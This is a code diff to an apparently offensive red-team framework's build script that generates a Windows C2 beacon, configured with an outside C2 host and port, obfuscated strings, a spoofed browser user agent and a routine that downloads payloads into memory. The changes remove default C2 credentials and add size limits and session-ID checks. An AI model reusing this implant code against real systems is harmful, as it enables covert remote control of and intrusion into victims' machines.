@@ -10,8 +10,8 @@ URL="https://10.10.14.91:4444"
 MALEABLE="/pleasesubscribe/v1/users/"
 CLIENT_ID="windows"
 C2_HOST="10.10.14.91"
-C2_USER="LazyOwn"
-C2_PASS="LazyOwn"
+C2_USER=""
+C2_PASS=""
 C2_PORT=4444
 AES_KEY=""
 USER_AGENT="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -227,6 +227,11 @@ PYAA
 )" || true
 fi
 
+if [[ -z "$C2_USER" || -z "$C2_PASS" ]]; then
+    echo "[-] C2 credentials are required: pass --c2-user and --c2-pass" >&2
+    exit 1
+fi
+
 # === XOR STRING TO BYTES ===
 xor_string() {
     local str="$1"
@@ -254,7 +259,7 @@ echo "MALEABLE: $MALEABLE"
 echo "CLIENT_ID: $CLIENT_ID"
 echo "C2_HOST: $C2_HOST"
 echo "C2_USER: $C2_USER"
-echo "C2_PASS: $C2_PASS"
+echo "C2_PASS: [redacted]"
 echo "C2_PORT: $C2_PORT"
 echo "AES_KEY: $AES_KEY"
 echo "USER_AGENT: $USER_AGENT"
@@ -530,6 +535,7 @@ unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
 #define DEBUG
 #define TIMEOUT $TIMEOUT
 #define MAX_RESPONSE_SIZE $MAX_SIZE
+#define MAX_DOWNLOAD_SIZE (64U * 1024U * 1024U)
 #define C2_URL "$URL"
 #define MALEABLE "$MALEABLE"
 #define CLIENT_ID "$CLIENT_ID"
@@ -2070,6 +2076,13 @@ BOOL load_lazyconf() {
         while (WinHttpReadData(hRequest, chunk, sizeof(chunk), &bytesRead)) {
             if (bytesRead == 0) break;
 
+            if (totalSize + bytesRead > MAX_RESPONSE_SIZE) {
+                printf("[-] Response exceeds MAX_RESPONSE_SIZE\n");
+                fflush(stdout);
+                free(response);
+                response = NULL;
+                break;
+            }
             char* newBuffer = realloc(response, totalSize + bytesRead + 1);
             if (!newBuffer) {
                 printf("[-] realloc failed\n");
@@ -5488,6 +5501,13 @@ char* retry_http_request(const char* url, const char* method, const char* data, 
             }
             if (bytesRead == 0) break;
             
+            if (totalSize + bytesRead > MAX_RESPONSE_SIZE) {
+                printf("[-] Response exceeds MAX_RESPONSE_SIZE\n");
+                fflush(stdout);
+                free(response);
+                response = NULL;
+                break;
+            }
             char* newBuffer = realloc(response, totalSize + bytesRead + 1);
             if (!newBuffer) {
                 printf("[-] Error realocando memoria\n");
@@ -5629,7 +5649,8 @@ static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
     WCHAR headers[768] = L"";
     if (strcmp(method, "POST") == 0)
         wcscpy(headers, L"Content-Type: application/octet-stream\r\n");
-    if (with_session && g_lb2_session_id[0]) {
+    if (with_session && g_lb2_session_id[0] &&
+        lb2_session_id_valid(g_lb2_session_id, strlen(g_lb2_session_id))) {
         WCHAR wsid[256];
         MultiByteToWideChar(CP_UTF8, 0, g_lb2_session_id, -1, wsid, (int)(sizeof(wsid)/sizeof(WCHAR)));
         wcscat(headers, L"X-LazyBeacon-Session: ");
@@ -5655,6 +5676,9 @@ static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
         got = 0;
         if (!WinHttpReadData(hRequest, chunk, sizeof(chunk), &got)) break;
         if (got == 0) break;
+        if (total + got > LB2_MAX_FRAME + LB2_HEADER_BYTES + LB2_TAG_BYTES) {
+            free(resp); resp = NULL; total = 0; break;
+        }
         unsigned char *next = (unsigned char *)realloc(resp, total + got + 1);
         if (!next) { free(resp); resp = NULL; total = 0; break; }
         resp = next;
@@ -5689,7 +5713,7 @@ static int lb2_ensure_session(void) {
     memcpy(reply_b64, val, vlen); reply_b64[vlen] = '\0';
     val = NULL; vlen = 0;
     if (lb2_json_field((const char *)resp.data, resp.len, "session_id", &val, &vlen) != 0 ||
-        vlen == 0 || vlen >= sizeof(g_lb2_session_id)) {
+        vlen == 0 || vlen >= sizeof(g_lb2_session_id) || !lb2_session_id_valid(val, vlen)) {
         free(reply_b64); free(resp.data); return -1;
     }
     memcpy(g_lb2_session_id, val, vlen); g_lb2_session_id[vlen] = '\0';
@@ -5823,6 +5847,11 @@ unsigned char* DownloadToBuffer(const char* url, DWORD* fileSize) {
     BYTE tmp[8192];
 
     while (WinHttpReadData(hRequest, tmp, sizeof(tmp), &bytesRead) && bytesRead) {
+        if (total + bytesRead > MAX_DOWNLOAD_SIZE) {
+            free(buffer);
+            buffer = NULL;
+            goto cleanup_request;
+        }
         unsigned char* newBuf = realloc(buffer, total + bytesRead);
         if (!newBuf) {
             free(buffer);
